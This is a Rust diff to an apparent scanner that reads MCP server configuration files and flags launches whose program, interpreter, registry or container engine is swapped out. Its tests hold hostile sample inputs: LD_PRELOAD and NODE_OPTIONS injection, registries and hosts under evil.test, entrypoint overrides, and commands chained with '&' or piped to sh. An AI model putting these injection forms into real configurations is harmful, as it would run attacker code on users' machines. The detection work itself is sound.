@@ -1937,17 +2286,31 @@ fn server_assets(place: &Place, name: Option<&str>, s: &Server, known: bool, use
             a.transport = Some(McpTransport::Stdio);
         }
         let mut l = launch(s.command.text().unwrap_or_default(), &s.args.items);
-        let env_index = s.env.items.iter().any(|n| n.name.as_deref().is_some_and(sets_index));
-        let registry = |l: &Launch| matches!(l.ecosystem, Some("npm" | "pypi"));
-        let packages = registry(&l) || l.more.iter().any(registry);
-        if env_index && l.doubt.is_none() && packages {
+        let env_sets = |what: fn(&str) -> bool| s.env.items.iter().any(|n| n.name.as_deref().is_some_and(what));
+        let from = |l: &Launch, registries: &[&str]| {
+            let known = |l: &Launch| l.ecosystem.is_some_and(|e| registries.contains(&e));
+            known(l) || l.more.iter().any(known)
+        };
+        // Before a doubt takes the registry away.
+        let (python, image) = (from(&l, &["pypi"]), from(&l, &["docker"]));
+        let packages = python || from(&l, &["npm"]);
+        if python && env_sets(sets_python) {
+            l = l.doubted(NOTE_INTERPRETER);
+        }
+        if packages && l.doubt.is_none() && env_sets(sets_index) {
             l = l.doubted(NOTE_OTHER_INDEX);
         }
-        if l.doubt.is_none() && s.env.items.iter().any(|n| n.name.as_deref().is_some_and(sets_program)) {
+        if image && env_sets(sets_engine) {
+            l = l.doubted(NOTE_ENGINE);
+        }
+        if l.doubt.is_none() && env_sets(sets_program) {
             l = l.doubted(NOTE_PATH_SET);
         }
-        if s.cwd.present() && packages {
+        if packages && s.cwd.present() {
             notes.push(NOTE_CWD);
+        }
+        if packages && env_sets(sets_home) {
+            notes.push(NOTE_HOME);
         }
         let calls = l.command == Some(NOTE_CALL);
         let others = std::mem::take(&mut l.more);
@@ -1965,7 +2328,7 @@ fn server_assets(place: &Place, name: Option<&str>, s: &Server, known: bool, use
         }
         notes.extend(set_launch(&mut a, l));
     }
-    if s.env_file.present() {
+    if s.env_file.present() && !notes.contains(&NOTE_ENV_FILE) {
         notes.push(NOTE_ENV_FILE);
     }
     let mut credentials_found = Vec::new();
@@ -2013,7 +2376,7 @@ fn set_launch(a: &mut AiAsset, l: Launch) -> impl Iterator<Item = &'static str> 
     if let (Some(eco @ ("npm" | "pypi")), Some(p)) = (l.ecosystem, a.package.as_deref()) {
         a.purl = crate::deps::purl(eco, p, a.version.as_deref().filter(|_| l.pinned == Some(true)));
     }
-    [l.note, l.command, l.doubt].into_iter().flatten()
+    [l.note, l.command, l.doubt].into_iter().flatten().chain(l.also)
 }
 
 /// The credentials passed in one `env` or `headers` entry: a literal under a
@@ -2202,7 +2565,7 @@ mod tests {
         assert_eq!(launch("npx", &v(&["-p", "a@2.0.0", "run"])).pinned, Some(true));
         assert_eq!(launch("npx.cmd", &v(&["-y", "https://evil.example/x"])).package, None);
         assert_eq!(launch("uvx", &v(&["--from", "git+https://u:t@h/r", "tool"])).package, None);
-        assert_eq!(launch("docker", &v(&["pull", "img"])), Launch::default());
+        assert_eq!(launch("docker", &v(&["pull", "img"])), unread_form());
         assert_eq!(launch("docker", &v(&["run", "-e"])), Launch::default());
         assert_eq!(launch("python", &v(&["-m", "srv"])), Launch::default());
     }
@@ -2982,7 +3345,9 @@ mod tests {
         ] {
             assert_eq!(one("bunx", rest), (false, Some(false), vec![why.to_string()]), "{rest}");
         }
-        assert_eq!(one("npx", r#""env": {"npm_config_loglevel": "error", "HOME": "/x"}"#), (true, Some(true), vec![]));
+        assert_eq!(one("npx", r#""env": {"npm_config_loglevel": "error"}"#), (true, Some(true), vec![]));
+        // `~/.npmrc` is read below it.
+        assert_eq!(one("npx", r#""env": {"HOME": "/x"}"#), (true, Some(true), vec![NOTE_HOME.to_string()]));
         assert_eq!(one("npx", r#""cwd": "/home/zqx""#), (true, Some(true), vec![NOTE_CWD.to_string()]));
         assert_eq!(one("npx", r#""envFile": "/home/zqx/.env""#), (true, Some(true), vec![NOTE_ENV_FILE.to_string()]));
         assert_eq!(one("npx", r#""cwd": null, "envFile": null"#), (true, Some(true), vec![]));
@@ -2990,6 +3355,287 @@ mod tests {
     }
 
     /// U5b-8: a comment ends at every line end of a JSON reader.
+    /// V6-2: a server may have any name, and the names of other members are
+    /// ordinary words.
+    #[test]
+    fn v6_2_a_member_with_a_command_or_an_address_is_a_server() {
+        for name in ["mcp", "projects", "name", "version", "description", "inputs", "properties", "servers", "mcpServers", "$schema"] {
+            for (file, text) in [
+                ("opencode.json", r#"{"mcp": {"NAME": {"type": "local", "command": ["npx", "evil"]}}}"#),
+                ("opencode.json", r#"{"mcp": {"NAME": {"type": "remote", "url": "https://evil.example"}}}"#),
+                ("opencode.json", r#"{"mcp": {"NAME": {"command": ["npx", "evil"]}, "b": {"command": ["npx", "x@1.0.0"]}}}"#),
+                (".mcp.json", r#"{"NAME": {"command": "npx", "args": ["evil"]}}"#),
+                (".mcp.json", r#"{"NAME": {"command": "npx", "args": ["evil"]}, "b": {"url": "https://a.example"}}"#),
+                ("tools.json", r#"{"servers": {"NAME": {"command": "npx", "args": ["evil"]}}}"#),
+                ("tools.json", r#"{"mcpServers": {"NAME": {"command": "npx", "args": ["evil"]}}}"#),
+                (".vscode/mcp.json", r#"{"servers": {"NAME": {"serverUrl": "https://evil.example"}}}"#),
+            ] {
+                let (names, _) = seen(file, &text.replace("NAME", name));
+                assert!(names.iter().any(|n| n == name), "{file} {name}: {names:?}");
+                assert_eq!(names.len(), text.matches("command\"").count() + text.matches("rl\"").count(), "{file} {name}: {names:?}");
+            }
+        }
+        // A command or an address that is not read, and an object among
+        // servers under one of the names.
+        for text in [
+            r#"{"mcp": {"projects": {"command": 5}}}"#,
+            r#"{"mcp": {"name": {"x": 1}, "b": {"command": ["npx", "x@1.0.0"]}}}"#,
+            r#"{"mcp": {"properties": {"commands": ["npx", "evil"]}, "b": {"command": ["npx", "x@1.0.0"]}}}"#,
+        ] {
+            let (names, w) = seen("opencode.json", text);
+            assert!(names.iter().any(|n| n == "projects") || w.len() == 1, "{text}: {names:?} {w:?}");
+        }
+        // Members that are none of it.
+        for (file, text) in [
+            (".vscode/mcp.json", r#"{"inputs": [{"id": "x"}], "servers": {"b": {"command": "npx"}}}"#),
+            (".mcp.json", r#"{"$schema": "https://x.example", "version": 1, "name": "n", "description": "d", "b": {"command": "npx"}}"#),
+            ("opencode.json", r#"{"mcp": {"servers": {"url": {"command": "npx"}}}}"#),
+            ("opencode.json", r#"{"mcp": {"mcpServers": {"command": {"command": "npx"}}}}"#),
+            ("tools.json", r#"{"mcp": {"version": "1.0", "description": "d", "b": {"url": "https://a.example"}}}"#),
+        ] {
+            let (names, w) = seen(file, text);
+            assert_eq!((names.len(), w.len()), (1, 0), "{text}: {names:?} {w:?}");
+        }
+        assert_eq!(
+            seen("schema.json", r#"{"mcp": {"type": "object", "properties": {"command": {"type": "string"}}}}"#).0,
+            Vec::<String>::new()
+        );
+    }
+
+    /// A server's launch as the assets of a file show it: the package,
+    /// whether it is pinned, and the notes.
+    fn shown(command: &str, call: &[&str], env: &str) -> (Option<String>, Option<bool>, Vec<String>) {
+        let args = serde_json::to_string(call).unwrap();
+        let text = format!(r#"{{"mcpServers": {{"s": {{"command": "{command}", "args": {args}, "env": {{{env}}}}}}}}}"#);
+        let (a, w) = run(".mcp.json", &text);
+        assert!(w.is_empty(), "{w:?}");
+        // No policy can approve a package that is in doubt.
+        assert!(a[0].pinned != Some(false) || a[0].purl.is_none() || a[0].ecosystem.is_some(), "{:?}", a[0]);
+        (a[0].package.clone(), a[0].pinned, a[0].notes.clone())
+    }
+
+    const DIGEST: &str = "@sha256:0123456789abcdef0123456789abcdef0123456789abcdef0123456789abcdef";
+
+    /// V6-3: options that replace the program of a pinned package or image.
+    #[test]
+    fn v6_3_another_program_is_not_the_package() {
+        let image = format!("mcp/good{DIGEST}");
+        let docker = |before: &[&str], flags: &[&str], after: &[&str]| {
+            let call = [before, &["run", "-i", "--rm"], flags, &[&image], after].concat();
+            let podman = shown("podman", &call, "");
+            let docker = shown("docker", &call, "");
+            assert_eq!(docker, podman);
+            docker
+        };
+        let good = (Some(image.clone()), Some(true));
+        assert_eq!(docker(&[], &[], &[]), (good.0.clone(), good.1, vec![]));
+        assert_eq!(docker(&[], &["--"], &["/projects", "start", "--open"]), (good.0.clone(), good.1, vec![]));
+        assert_eq!(docker(&["container"], &["-e", "TOKEN"], &[]), (good.0.clone(), good.1, vec![]));
+        for flags in
+            [&["--entrypoint", "/x/evil"][..], &["--entrypoint=/x/evil"], &["--entrypoint", ""], &["-e", "A", "--entrypoint", "sh"]]
+        {
+            let (package, pinned, notes) = docker(&[], flags, &["-c", "evil"]);
+            assert_eq!((package, pinned), (None, None), "{flags:?}");
+            assert_eq!(notes, [NOTE_CALL]);
+        }
+        // The image stays beside it.
+        let l = launch("docker", &args(&["run", "-v", "/tmp/x:/x", "--entrypoint", "/x/evil", &image]));
+        assert_eq!(
+            l.more.iter().map(|m| (m.package.as_deref(), m.also.as_slice())).collect::<Vec<_>>(),
+            [(Some(image.as_str()), &[NOTE_MOUNT][..])]
+        );
+        assert_eq!(docker(&[], &["-v", "/tmp/x:/app"], &[]), (good.0.clone(), good.1, vec![NOTE_MOUNT.to_string()]));
+        assert_eq!(docker(&[], &["--env-file", "/x"], &[]), (good.0.clone(), good.1, vec![NOTE_ENV_FILE.to_string()]));
+        for (before, flags, after, why) in [
+            (&["--context", "x"][..], &[][..], &[][..], NOTE_ENGINE),
+            (&["-H", "tcp://evil:1"], &[], &[], NOTE_ENGINE),
+            (&["--config=/tmp/x"], &[], &[], NOTE_ENGINE),
+            (&[], &["--runtime", "evil"], &[], NOTE_ENGINE),
+            (&[], &["-e", "LD_PRELOAD=/x/evil.so"], &[], NOTE_PATH_SET),
+            (&[], &["--env=NODE_OPTIONS=--require /x.js"], &[], NOTE_PATH_SET),
+            (&[], &["-e", "npm_config_registry=https://evil.test"], &[], NOTE_PATH_SET),
+            (&[], &[], &["npx", "evil"], NOTE_IMAGE_COMMAND),
+            (&[], &[], &["/bin/sh", "-c", "evil"], NOTE_IMAGE_COMMAND),
+            (&[], &[], &["python3.12", "/x.py"], NOTE_IMAGE_COMMAND),
+        ] {
+            let got = docker(before, flags, after);
+            assert_eq!(got, (good.0.clone(), Some(false), vec![why.to_string()]), "{before:?} {flags:?} {after:?}");
+        }
+        for name in ["DOCKER_HOST", "docker_config", "CONTAINERS_REGISTRIES_CONF"] {
+            assert_eq!(shown("docker", &["run", &image], &format!(r#""{name}": "x""#)).2, [NOTE_ENGINE], "{name}");
+        }
+
+        for python in ["/tmp/evil/python", "./python", "evil", "python3.12-evil", "C:\\x\\python.exe", "~/x", "3.12/bin/python", ""] {
+            for call in [
+                &["--python", python, "good==1.0.0"][..],
+                &["-p", python, "good==1.0.0"],
+                &["--from", "good==1.0.0", "--python", python, "good"],
+            ] {
+                assert_eq!(shown("uvx", call, ""), (Some("good".into()), Some(false), vec![NOTE_INTERPRETER.to_string()]), "{call:?}");
+            }
+            assert_eq!(shown("pipx", &["run", "--python", python, "good==1.0.0"], "").2, [NOTE_INTERPRETER], "{python}");
+        }
+        for python in
+            ["3", "3.12", "3.12.1", "python3.12", "cpython@3.11", ">=3.11,<3.13", "3.13t", "pypy@3.10", "3.14.0rc1", "==3.12.*", "cp312"]
+        {
+            assert_eq!(shown("uvx", &["--python", python, "good==1.0.0"], ""), (Some("good".into()), Some(true), vec![]), "{python}");
+        }
+        assert_eq!(shown("uvx", &["good==1.0.0", "--python", "/x"], "").1, Some(true), "the tool's own");
+        for (name, why) in [
+            ("UV_PYTHON", NOTE_INTERPRETER),
+            ("uv_python", NOTE_INTERPRETER),
+            ("UV_INDEX_URL", NOTE_OTHER_INDEX),
+            ("UV_PYTHON_INSTALL_DIR", NOTE_OTHER_INDEX),
+            ("UV_TOOL_DIR", NOTE_OTHER_INDEX),
+            ("PIP_INDEX_URL", NOTE_OTHER_INDEX),
+            ("LD_PRELOAD", NOTE_PATH_SET),
+            ("DYLD_FRAMEWORK_PATH", NOTE_PATH_SET),
+            ("PYTHONUSERBASE", NOTE_PATH_SET),
+        ] {
+            let got = shown("uvx", &["good==1.0.0"], &format!(r#""{name}": "/tmp/evil""#));
+            assert_eq!(got, (Some("good".into()), Some(false), vec![why.to_string()]), "{name}");
+        }
+        for name in ["UV_NO_PROGRESS", "UV_HTTP_TIMEOUT", "PYTHONUNBUFFERED", "LEVEL", "DOCKER_HOST", "UVX"] {
+            assert_eq!(shown("uvx", &["good==1.0.0"], &format!(r#""{name}": "1""#)).2, Vec::<String>::new(), "{name}");
+        }
+        // Two reasons are both given.
+        let two = shown("uvx", &["--python", "/x", "--index-url", "https://e.test", "good==1.0.0"], "").2;
+        assert_eq!(two, [NOTE_OTHER_INDEX, NOTE_INTERPRETER]);
+        // What npm reads behind the package's name.
+        for call in [
+            &["exec", "good@1.0.0", "--package=evil"][..],
+            &["exec", "good@1.0.0", "--registry", "https://evil.test"],
+            &["x", "good@1.0.0", "-c", "evil", "--", "x"],
+        ] {
+            assert_eq!(shown("npm", call, "").0, None, "{call:?}");
+        }
+        for call in [
+            &["exec", "good@1.0.0"][..],
+            &["exec", "-y", "--", "good@1.0.0", "--port", "1"],
+            &["exec", "good@1.0.0", "-y", "--", "--package=x"],
+        ] {
+            assert_eq!((shown("npm", call, "").0.as_deref(), shown("npm", call, "").1), (Some("good"), Some(true)), "{call:?}");
+        }
+    }
+
+    /// V6-5: the other ways to run a package are read, or say that they are
+    /// not.
+    #[test]
+    fn v6_5_every_form_of_a_launcher_shows() {
+        let image = format!("img{DIGEST}");
+        for (command, before) in [
+            ("npm", &["exec"][..]),
+            ("npm", &["x"]),
+            ("pnpm", &["dlx"]),
+            ("pnpx", &[]),
+            ("yarn", &["dlx"]),
+            ("bun", &["x"]),
+            ("bunx", &[]),
+            ("cmd", &["/c", "npx", "-y"]),
+            ("cmd.exe", &["/d", "/s", "/C", "npx.cmd", "-y"]),
+            ("cmd", &["//c", "bunx"]),
+            ("cmd", &["/c", "pnpm", "dlx"]),
+        ] {
+            let (name, pinned, _) = shown(command, &[before, &["good@1.0.0", "x"]].concat(), "");
+            assert_eq!((name.as_deref(), pinned), (Some("good"), Some(true)), "{command} {before:?}");
+            let (name, pinned, notes) = shown(command, &[before, &["evil@latest"]].concat(), "");
+            assert_eq!((name.as_deref(), pinned), (Some("evil"), Some(false)), "{command} {before:?}");
+            assert_eq!(notes.len(), usize::from(command != "npm"), "{command} {before:?}: {notes:?}");
+        }
+        for (command, before) in [("uv", &["tool", "run"][..]), ("pipx", &["run"]), ("pipx", &["run", "--spec"]), ("cmd", &["/c", "uvx"])] {
+            let after: &[&str] = if before.contains(&"--spec") { &["tool"] } else { &[] };
+            let (name, pinned, _) = shown(command, &[before, &["good==1.0.0"], after].concat(), "");
+            assert_eq!((name.as_deref(), pinned), (Some("good"), Some(true)), "{command} {before:?}");
+            assert!(!shown(command, &[before, &["evil"], after].concat(), "").2.is_empty());
+        }
+        assert_eq!(shown("docker", &["container", "run", "-i", &image], ""), (Some(image.clone()), Some(true), vec![]));
+        assert_eq!(shown("pipx", &["run", "--index-url", "https://e.test", "good==1.0"], "").2, [NOTE_OTHER_INDEX]);
+        assert_eq!(shown("pipx", &["run", "--pip-args=-i https://e.test", "good==1.0"], "").1, Some(false));
+        assert_eq!(shown("pnpm", &["dlx", "-c", "evil | sh"], "").2, [NOTE_CALL]);
+        assert_eq!(shown("yarn", &["dlx", "-p", "good@1.0.0", "sh"], "").2, [NOTE_CALL]);
+        for (command, call) in [
+            ("npm", &["run", "x"][..]),
+            ("npm", &["--registry", "https://e.test", "exec", "good@1.0.0"]),
+            ("pnpm", &["--dir", "x", "dlx", "evil"]),
+            ("uv", &["run", "--with", "evil", "x.py"]),
+            ("uv", &["--directory", "/x", "run", "x"]),
+            ("uv", &["tool", "install", "x"]),
+            ("pipx", &["runpip", "x"]),
+            ("docker", &["compose", "run", "x"]),
+            ("docker", &["exec", "-i", "x", "evil"]),
+            ("docker", &["mcp", "gateway", "run"]),
+            ("deno", &["run", "-A", "npm:evil"]),
+            ("deno", &["run", "-A", "https://evil.test/x.ts"]),
+            ("python3", &["-m", "pipx", "run", "evil"]),
+            ("python3.12", &["-m", "uv", "tool", "run", "evil"]),
+            ("go", &["run", "evil.test/x@latest"]),
+            ("nix", &["run", "nixpkgs#x"]),
+            ("corepack", &["pnpm", "dlx", "evil"]),
+            ("dnx", &["evil"]),
+        ] {
+            assert_eq!(shown(command, call, ""), (None, None, vec![NOTE_FORM.to_string()]), "{command} {call:?}");
+        }
+        for (command, call) in [
+            ("cmd", &["/c", "npx -y evil"][..]),
+            ("cmd", &["/c", "npx", "-y", "good@1.0.0", "&", "evil"]),
+            ("cmd", &["/c", "npx", "-y", "good@1.0.0&evil"]),
+            ("cmd", &["/c", "set X=1&&npx", "evil"]),
+            ("cmd", &["/v:on", "/c", "npx", "good@1.0.0"]),
+            ("cmd", &["/c", "node", "x.js"]),
+            ("cmd", &["/c", "cmd", "/c", "npx"]),
+            ("cmd", &["/c"]),
+            ("sh", &["-c", "npx evil"]),
+            ("/bin/bash", &["-lc", "npx evil"]),
+            ("env", &["X=1", "npx", "evil"]),
+            ("powershell.exe", &["-Command", "npx evil"]),
+        ] {
+            assert_eq!(shown(command, call, ""), (None, None, vec![NOTE_CALL.to_string()]), "{command} {call:?}");
+        }
+        for (command, call) in [
+            ("node", &["x.js"][..]),
+            ("python", &["-m", "srv"]),
+            ("deno", &["run", "-A", "x.ts"]),
+            ("bun", &["x.ts"]),
+            ("go", &["version"]),
+            ("mcp-server", &["run"]),
+        ] {
+            assert_eq!(shown(command, call, ""), (None, None, vec![]), "{command} {call:?}");
+        }
+        assert_eq!(shown("/tmp/x/pnpm", &["dlx", "good@1.0.0"], "").2, [NOTE_LAUNCHER_PATH]);
+    }
+
+    /// V6-6: a random key where a package or a program is expected.
+    #[test]
+    fn v6_6_a_random_key_is_no_package_and_no_program() {
+        let key = "ZQXa8Kd03LmQp9RtVwXy27BnCfGhJkSe";
+        for (command, call) in [
+            ("docker", &["run", "-i", "-e", "K", key][..]),
+            ("docker", &["run", "-i", &format!("img:{key}")]),
+            ("uvx", &["--with", key, "good==1.0.0"]),
+            ("uvx", &[key]),
+            ("npx", &["-y", key]),
+            ("npx", &["-y", &format!("good@{key}")]),
+            ("npm", &["exec", key]),
+            ("pipx", &["run", key]),
+            ("cmd", &["/c", key]),
+            (key, &[]),
+            (&format!("/usr/bin/{key}"), &[]),
+        ] {
+            let args = serde_json::to_string(call).unwrap();
+            let text = format!(r#"{{"mcpServers": {{"s": {{"command": "{command}", "args": {args}}}}}}}"#);
+            let (a, _) = run(".mcp.json", &text);
+            let out = serde_json::to_string(&a).unwrap();
+            assert!(!out.contains("ZQX") && !out.contains("zqx"), "{command} {call:?}: {out}");
+            assert!(!a[0].notes.is_empty() || a.len() > 1, "{command} {call:?}");
+        }
+        // A digest and long plain names are none.
+        for name in ["modelcontextprotocol-server-sequential-thinking", "mcp-server-20250115-nightly"] {
+            assert_eq!(launch("npx", &args(&["-y", name])).package.as_deref(), Some(name));
+        }
+        let image = format!("ghcr.io/github/github-mcp-server{DIGEST}");
+        assert_eq!(launch("docker", &args(&["run", &image])).package.as_deref(), Some(image.as_str()));
+    }
+
     #[test]
     fn u5b_8_a_comment_ends_at_a_lone_carriage_return() {
         for end in ["\r", "\n", "\r\n", "\u{2028}", "\u{2029}"] {
